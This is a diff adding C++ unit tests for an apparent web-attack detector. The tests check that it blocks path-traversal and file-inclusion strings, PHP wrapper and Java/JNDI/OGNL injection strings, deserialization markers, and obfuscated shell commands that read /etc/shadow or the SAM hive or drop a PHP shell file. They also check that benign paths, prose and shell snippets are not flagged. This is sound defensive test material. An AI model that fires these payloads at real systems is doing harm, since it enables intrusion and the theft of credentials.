@@ -281,6 +281,132 @@ TEST(AccuracyAuditTest, SsrfProseRelaxationNeverBypassesImdsOrStandaloneUrls) {
   }
 }
 
+// ============================================================================
+// 7. Carbon Wave: Deep Structural LFI Recall & Static-Asset / Prose Anti-FP
+// ============================================================================
+TEST(AccuracyAuditTest, DeepStructuralLfiWrappersAndStaticAssetAntiFp) {
+  const std::vector<std::string_view> lfi_structural = {
+      "..;/..;/etc/group",
+      "..././..././etc/gshadow",
+      "0x2e0x2e/0x2e0x2e/etc/fstab",
+      "Li4vLi4vZXRjL3Bhc3N3ZA==",
+      "..%f0%80%80%af..%f0%80%80%afetc/passwd",
+      "file=C:\\Windows\\system.ini",
+      "target=/proc/self/mounts",
+      "cfg=WEB-INF/applicationContext.xml",
+      "expect://whoami",
+      "phar://./uploads/avatar.phar/manifest.txt",
+      "jar:file:/var/app/plugin.jar!/META-INF/MANIFEST.MF",
+      "data:text/plain;base64,PD9waHAgcGhwaW5mbygpOz8+",
+  };
+  for (std::string_view p : lfi_structural) {
+    const auto d = evalPayload(p, FieldType::Any);
+    EXPECT_EQ(d.route, TriEngineRoute::BlockHighConfidence)
+        << "Structural LFI missed: " << p << " fused=" << int(d.fused_score);
+  }
+
+  const std::vector<std::string_view> benign_paths_and_prose = {
+      "../../static/fonts/inter-latin.woff2",
+      "../../assets/hero-banner.webp?rev=42",
+      "https://cdn.example.org/static/v2/bundle.css",
+      "See /etc/resolv.conf documentation for DNS search domain examples.",
+  };
+  for (std::string_view p : benign_paths_and_prose) {
+    const auto d = evalPayload(p, FieldType::Any);
+    EXPECT_NE(d.route, TriEngineRoute::BlockHighConfidence)
+        << "Benign path/prose FP: " << p << " fused=" << int(d.fused_score);
+  }
+}
+
+// ============================================================================
+// 8. Carbon Wave: Java / PHP / Node Deserialization & Markdown/Prose Anti-FP
+// ============================================================================
+TEST(AccuracyAuditTest, JavaPhpNodeStructuralAstAndMarkdownLinkAntiFp) {
+  const std::vector<std::string_view> java_php_attacks = {
+      "class.module.classLoader.DefaultAssertionStatus=true",
+      "user.class['classLoader'].resources.dirContext=1",
+      "#_memberAccess['allowStaticMethodAccess']=true",
+      "&dollar;&lbrace;jndi:rmi://10.20.30.40:1099/obj&rbrace;",
+      "*{T(org.springframework.util.StreamUtils)}",
+      "<?=passthru('id')?>",
+      "$_SERVER['DOCUMENT_ROOT']",
+      "$fn_call('uname')",
+      "system/*comment*/('id')",
+      "(['system'])[0]('uname')",
+      "allow_url_include=On",
+      R"raw({"fn":"_$$ND_FUNC$$_function(){return 1;}()"})raw",
+  };
+  for (std::string_view p : java_php_attacks) {
+    const auto d = evalPayload(p, FieldType::Any);
+    EXPECT_EQ(d.route, TriEngineRoute::BlockHighConfidence)
+        << "Java/PHP/Node attack missed: " << p << " fused=" << int(d.fused_score);
+  }
+
+  // Raw binary 0xACED0005 Java serialization header & unaligned Base64 stream prefixes
+  const std::string raw_java("\xac\xed\x00\x05\x73\x72\x00\x0ejava.lang.Long", 22);
+  EXPECT_EQ(evalPayload(raw_java, FieldType::Any).route, TriEngineRoute::BlockHighConfidence);
+  EXPECT_EQ(evalPayload("prefixKztAAXNyAA5qYXZhLmxhbmcuTG9uZw==", FieldType::Any).route,
+            TriEngineRoute::BlockHighConfidence);
+
+  // Anti-FP guards: Markdown hyperlinks after "system"/"Execute", "Java runtime", XML prolog
+  const std::vector<std::string_view> benign_guards = {
+      "Execute the build system steps in [CMake Guide](https://cmake.org/documentation) first.",
+      "* [easily integrate with your build system](https://learn.example.com/build-integration)",
+      "This container bundles the Java runtime environment for cross-platform CLI execution.",
+      R"(<?xml version="1.0" encoding="UTF-8"?><health><status>ok</status></health>)",
+      R"(logger.system("worker started cleanly"))",
+  };
+  for (std::string_view p : benign_guards) {
+    const auto d = evalPayload(p, FieldType::Any);
+    EXPECT_NE(d.route, TriEngineRoute::BlockHighConfidence)
+        << "Benign Java/PHP/Markdown FP: " << p << " fused=" << int(d.fused_score)
+        << " lang=" << int(d.syntax.lang);
+  }
+}
+
+// ============================================================================
+// 9. Carbon Wave: CMDi Glob/Brace/Empty-Var Evasion & Shell/SQL Code Anti-FP
+// ============================================================================
+TEST(AccuracyAuditTest, CmdiBraceGlobObfuscationAndShellSqlAntiFp) {
+  const std::vector<std::string_view> cmdi_evasions = {
+      "{cat,/etc/shadow}",
+      "{uname,-a}",
+      "/bin/c?t /etc/passwd",
+      "/??" "?/??t /etc/hosts",
+      "w$@hoami",
+      "u$()name -a",
+      "find /etc -name shadow -exec cat {} \\;",
+      "ipconfig /all",
+      "reg query HKLM\\SAM",
+      "; echo '<?php' > shell_drop.php",
+  };
+  for (std::string_view p : cmdi_evasions) {
+    const auto d = evalPayload(p, FieldType::Any);
+    EXPECT_EQ(d.route, TriEngineRoute::BlockHighConfidence)
+        << "CMDi evasion missed: " << p << " fused=" << int(d.fused_score);
+  }
+
+  // Benign shell/code/prose constructs that must NOT false-positive in FieldType::Any
+  const std::vector<std::string_view> benign_shell_sql = {
+      "```sh\nmkdir build && cmake -B build\n```",
+      "# echo sample | od -c\nCONFIG_MODE=production",
+      "DAEMON_BIN=/usr/local/bin/socat",
+      "status_step\necho \">>>>> STAGE COMPLETE\"",
+      "kubectl get pods -n staging | grep Running",
+      "1; call when you arrive at the front desk",
+      "2; exec will review the budget tomorrow",
+      "if target_env == 'posix' and retry_limit == 0:",
+      "cur.execute(\"SELECT * FROM products WHERE sku = %s\", (sku,))",
+      "search_root = '.' # fallback directory",
+  };
+  for (std::string_view p : benign_shell_sql) {
+    const auto d = evalPayload(p, FieldType::Any);
+    EXPECT_NE(d.route, TriEngineRoute::BlockHighConfidence)
+        << "Benign Shell/SQL FP: " << p << " fused=" << int(d.fused_score)
+        << " lang=" << int(d.syntax.lang);
+  }
+}
+
 } // namespace
 } // namespace Common
 } // namespace Wge
